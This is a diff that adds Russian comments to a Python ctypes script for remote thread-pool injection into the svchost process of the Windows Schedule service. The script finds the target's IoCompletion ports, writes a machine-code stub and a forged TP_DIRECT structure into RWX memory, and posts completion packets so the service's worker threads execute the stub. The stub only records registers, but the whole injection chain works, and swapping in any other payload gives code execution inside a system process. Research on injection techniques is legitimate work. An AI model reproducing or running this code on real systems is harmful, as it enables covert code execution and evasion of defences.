@@ -1,3 +1,21 @@
+"""Маркерный инъектор через порт завершения (Remote TP_DIRECT Insertion).
+
+Что делает:
+  1. Находит PID процесса svchost.exe, который хостит службу Schedule.
+  2. Перебирает хэндлы этого процесса и оставляет только IoCompletion.
+  3. Открывает процесс с маской 0x478 (DUP_HANDLE + права на память).
+  4. Пишет в цель маркерный stub и 72-байтовую структуру TP_DIRECT,
+     в которой по смещению +0x38 лежит адрес stub.
+  5. Дублирует хэндлы портов и кладёт в них completion-пакет с ключом —
+     адресом структуры. Пул потоков цели вызывает stub.
+  6. Stub пишет rcx/rdx/r8 в маркерную страницу и возвращается; скрипт
+     читает маркер и печатает значения.
+
+Полезной нагрузки нет: это проверка, что callback реально исполняется
+в пуле целевого процесса. Только изолированная ВМ, запуск от администратора
+с включённым SeDebugPrivilege.
+"""
+
 import ctypes
 import ctypes.wintypes as wt
 import os
@@ -6,6 +24,7 @@ import subprocess
 import sys
 import time
 
+# kernel32/ntdll и структуры, нужные для NtOpenProcess и работы с памятью цели.
 k32 = ctypes.WinDLL("kernel32", use_last_error=True)
 ntdll = ctypes.WinDLL("ntdll")
 
@@ -25,6 +44,7 @@ class CLIENT_ID(ctypes.Structure):
     _fields_ = [("UniqueProcess", wt.HANDLE), ("UniqueThread", wt.HANDLE)]
 
 
+# Прототипы: без argtypes/restype ctypes на x64 может испортить handle/размер.
 k32.VirtualAllocEx.argtypes = [wt.HANDLE, wt.LPVOID, ctypes.c_size_t, wt.DWORD, wt.DWORD]
 k32.VirtualAllocEx.restype = wt.LPVOID
 k32.WriteProcessMemory.argtypes = [wt.HANDLE, wt.LPVOID, wt.LPCVOID, ctypes.c_size_t,
@@ -37,6 +57,7 @@ k32.PostQueuedCompletionStatus.argtypes = [wt.HANDLE, wt.DWORD, ctypes.c_size_t,
 
 
 def nt_open(pid, access):
+    """Открыть процесс по PID через NtOpenProcess и вернуть (handle, status)."""
     oa = OBJECT_ATTRIBUTES()
     oa.Length = ctypes.sizeof(OBJECT_ATTRIBUTES)
     cid = CLIENT_ID(wt.HANDLE(pid), None)
@@ -47,23 +68,27 @@ def nt_open(pid, access):
 
 
 def system_handles():
+    """Снять SystemHandleInformation (класс 64) с ростом буфера при STATUS_INFO_LENGTH_MISMATCH."""
     size = 1 << 20
     while True:
         buf = ctypes.create_string_buffer(size)
         ret = wt.ULONG(0)
         st = ntdll.NtQuerySystemInformation(64, buf, size, ctypes.byref(ret))
         if (st & 0xFFFFFFFF) == 0xC0000004:
+            # Буфера не хватило: берём предложенный размер с запасом и повторяем.
             size = max(ret.value + 0x10000, size * 2)
             continue
         return (st & 0xFFFFFFFF), buf.raw[:ret.value]
 
 
 def type_index_of_own_port():
+    """Узнать индекс типа IoCompletion: создать свой порт и найти его в таблице хэндлов."""
     own = k32.CreateIoCompletionPort(wt.HANDLE(-1), None, 0, 0)
     st, data = system_handles()
     count = struct.unpack_from("<I", data, 0)[0]
     off = 16
     for _ in range(count):
+        # Формат SYSTEM_HANDLE_TABLE_ENTRY_INFO: PID +8, handle +16, type index +30.
         pid = struct.unpack_from("<Q", data, off + 8)[0]
         h = struct.unpack_from("<Q", data, off + 16)[0]
         typ = struct.unpack_from("<H", data, off + 30)[0]
@@ -74,6 +99,7 @@ def type_index_of_own_port():
 
 
 def ports_of(pid, ti):
+    """Вернуть хэндлы цели, у которых PID совпадает с pid, а тип — IoCompletion (ti)."""
     st, data = system_handles()
     count = struct.unpack_from("<I", data, 0)[0]
     out = []
@@ -89,6 +115,7 @@ def ports_of(pid, ti):
 
 
 def find_svchost(service):
+    """Найти PID svchost.exe, в котором работает служба (например, Schedule)."""
     out = subprocess.check_output(["tasklist", "/svc", "/fo", "csv", "/nh"],
                                   text=True, encoding="cp866", errors="ignore")
     for line in out.splitlines():
@@ -98,31 +125,45 @@ def find_svchost(service):
     return None
 
 
+# 1. Цель — svchost службы Schedule, как в разобранном образце.
 pid = find_svchost("Schedule")
 if not pid:
     sys.exit(1)
 
+# 2. Узнаём тип IoCompletion и собираем порты цели.
 ti = type_index_of_own_port()
 ports = ports_of(pid, ti)
 print("портов в svchost:", [hex(h) for h in ports])
 
+# 3. 0x478 = QUERY_INFORMATION (0x400) | DUP_HANDLE (0x40) |
+#    VM_WRITE (0x20) | VM_OPERATION (0x10) | VM_READ (0x8).
+#    DUP_HANDLE нужен, чтобы продублировать хэндл чужого IOCP.
 hproc, st = nt_open(pid, 0x478)
 if not hproc:
     sys.exit(1)
 
+# 4. code_addr — RWX-память под stub; mark_addr — RW-память под маркер.
 code_addr = k32.VirtualAllocEx(hproc, None, 0x1000, 0x3000, 0x40)
 mark_addr = k32.VirtualAllocEx(hproc, None, 0x1000, 0x3000, 0x04)
 written = ctypes.c_size_t(0)
+
+# Stub: mov rax, mark_addr; mov [rax], rcx; mov [rax+8], rdx;
+#       mov [rax+0x10], r8; ret.
+# То есть callback просто сохраняет первые три аргумента и возвращается.
 code = (b"\x48\xb8" + struct.pack("<Q", ctypes.cast(mark_addr, ctypes.c_void_p).value)
         + b"\x48\x89\x08\x48\x89\x50\x08\x4c\x89\x40\x10\xc3")
 k32.WriteProcessMemory(hproc, code_addr, code, len(code), ctypes.byref(written))
 
+# 5. Поддельная TP_DIRECT: 0x48 байт, по +0x38 — адрес callback.
+#    Остальные поля нулевые; полный layout мы не проверяли.
 ctx_addr = ctypes.cast(code_addr, ctypes.c_void_p).value + 0x200
 ctx = bytearray(0x48)
 struct.pack_into("<Q", ctx, 0x38, ctypes.cast(code_addr, ctypes.c_void_p).value)
 buf = (ctypes.c_char * len(ctx)).from_buffer(ctx)
 k32.WriteProcessMemory(hproc, ctypes.c_void_p(ctx_addr), buf, len(ctx), ctypes.byref(written))
 
+# 6. Дублируем каждый IoCompletion-порт и кладём пакет с ключом = ctx_addr.
+#    lpOverlapped = NULL: в этом пути пул идёт по ключу.
 posted = 0
 for h in ports:
     dup = wt.HANDLE(0)
@@ -131,6 +172,8 @@ for h in ports:
         if k32.PostQueuedCompletionStatus(dup, 0, ctx_addr, None):
             posted += 1
 
+# 7. Ждём, пока воркер цели вызовет stub, и читаем маркер.
+#    rcx = TP_CALLBACK_INSTANCE, rdx = адрес TP_DIRECT, r8 = 0.
 time.sleep(2)
 raw = ctypes.create_string_buffer(24)
 got = ctypes.c_size_t(0)
